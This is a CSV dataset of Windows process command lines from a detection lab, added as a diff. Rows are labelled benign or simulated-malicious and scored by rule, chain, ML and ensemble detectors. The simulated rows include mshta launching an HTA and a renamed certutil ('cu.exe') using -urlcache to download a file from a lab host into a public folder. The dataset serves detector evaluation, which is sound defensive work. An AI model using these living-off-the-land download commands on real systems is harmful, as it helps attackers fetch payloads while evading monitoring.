@@ -1,0 +1,145 @@
+ProcessGuid,scenario_id,label,CommandLine,rule_flag,chain_flag,ml_pred,vote_sum,ensemble_or,ensemble_majority
+{15b19e37-acdc-6af9-f403-000000000500},BG,benign,"""C:\Windows\system32\mshta.exe"" ""C:\Program Files\LabHelpdesk\helpdesk.hta""",0,0,0,0,0,0
+{15b19e37-acb2-6af9-f303-000000000500},BG,benign,"""C:\Windows\system32\certutil.exe"" -store My",0,0,0,0,0,0
+{15b19e37-ac97-6af9-f203-000000000500},BG,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\Windows\System32\notepad.exe MD5",0,0,0,0,0,0
+{15b19e37-ac75-6af9-f103-000000000500},BG,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\Windows\System32\calc.exe SHA256",0,0,0,0,0,0
+{15b19e37-9ee9-6af9-8803-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9edf-6af9-8003-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9ed9-6af9-7d03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9ecf-6af9-7703-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9eae-6af9-6103-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9ea8-6af9-5c03-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9e7a-6af9-3b03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9e70-6af9-3503-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9e3f-6af9-1803-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9e32-6af9-0d03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9e2f-6af9-0a03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9e1e-6af9-ff02-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9df0-6af9-de02-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9ddd-6af9-d202-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9dca-6af9-c802-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9dc3-6af9-c002-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9d98-6af9-a502-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9d88-6af9-9902-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9d85-6af9-9802-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9d7e-6af9-9302-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9d5a-6af9-7a02-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9d4a-6af9-7202-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9d1c-6af9-5102-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9d16-6af9-4e02-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9d05-6af9-3d02-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9cf8-6af9-3802-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9cc7-6af9-1402-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9cb3-6af9-0602-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9cac-6af9-0002-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9c98-6af9-ec01-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9c85-6af9-e001-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9c64-6af9-c701-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9c36-6af9-a901-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9c32-6af9-a501-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9c2c-6af9-a201-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9c25-6af9-9b01-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9bfa-6af9-7901-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9be4-6af9-6a01-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-9bd6-6af9-6101-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-9bcc-6af9-5901-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a5cd-6af9-f305-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a5b6-6af9-e505-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a587-6af9-c405-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a584-6af9-bf05-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a57e-6af9-bc05-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a55f-6af9-9d05-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a542-6af9-8805-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a535-6af9-8105-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a525-6af9-7705-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a51e-6af9-6f05-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a4e7-6af9-4c05-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a4e4-6af9-4b05-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a4c5-6af9-3305-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a4b2-6af9-2405-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a49b-6af9-1405-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a498-6af9-1305-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a477-6af9-fb04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a46d-6af9-f504-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a440-6af9-d804-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a433-6af9-d204-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a428-6af9-c804-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a41e-6af9-c104-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a3ee-6af9-a204-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a3e0-6af9-9404-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a3d7-6af9-8f04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a3c6-6af9-8604-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a3a8-6af9-7204-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a391-6af9-6204-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a378-6af9-5104-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a367-6af9-4004-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a343-6af9-2e04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a32f-6af9-2204-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a31a-6af9-1404-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a30c-6af9-0604-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a2f9-6af9-fd03-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a2eb-6af9-f403-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a2c9-6af9-de03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a2b9-6af9-d603-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a294-6af9-ba03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a276-6af9-ab03-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-aa8c-6af9-f905-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-aa86-6af9-f305-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-aa54-6af9-d005-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-aa4d-6af9-ce05-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-aa37-6af9-bf05-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-aa25-6af9-b005-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a9f5-6af9-9005-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a9eb-6af9-8905-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a9e1-6af9-8505-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a9c4-6af9-7005-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a9b6-6af9-6605-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a9af-6af9-6005-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a98f-6af9-4b05-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a974-6af9-3905-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a95a-6af9-2305-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a94a-6af9-1805-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a93a-6af9-0e05-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a92a-6af9-0405-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a90a-6af9-ec04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a8ef-6af9-dd04-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a8d9-6af9-d104-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a8c2-6af9-bd04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a89b-6af9-a304-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a894-6af9-9e04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a891-6af9-9d04-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a86d-6af9-8204-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a854-6af9-7304-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a846-6af9-6704-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a830-6af9-5a04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a823-6af9-5504-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a7f0-6af9-3204-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a7ea-6af9-2c04-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a7e0-6af9-2504-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a7d1-6af9-1c04-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a7a5-6af9-ff03-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a7a2-6af9-fb03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a78a-6af9-ec03-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a77e-6af9-e303-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-a75f-6af9-ce03-000000000500},P01,malicious_sim,mshta.exe  C:\D05_Lab\samples\admin_tool.hta ,1,1,1,3,1,1
+{15b19e37-a746-6af9-bb03-000000000500},B01,benign,"""C:\Windows\system32\certutil.exe"" -hashfile C:\D05_Lab\samples\report.txt SHA256 ",0,0,0,0,0,0
+{15b19e37-b5ea-6af9-4d06-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b5de-6af9-4406-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b5d1-6af9-3a06-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b5cb-6af9-3606-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b5be-6af9-2c06-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b5bb-6af9-2a06-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b5b1-6af9-2306-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b5a7-6af9-1b06-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b59b-6af9-1106-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b58e-6af9-0806-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b58b-6af9-0606-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b57e-6af9-fd05-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b574-6af9-f605-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b56e-6af9-f105-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b55e-6af9-e505-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b554-6af9-de05-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b551-6af9-dc05-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b545-6af9-d205-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b538-6af9-c805-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
+{15b19e37-b534-6af9-c605-000000000500},V02,malicious_sim,"""C:\Users\Public\cu.exe"" -urlcache -split -f http://192.168.153.1:8000/marker.txt C:\Users\Public\m.txt ",1,1,1,3,1,1
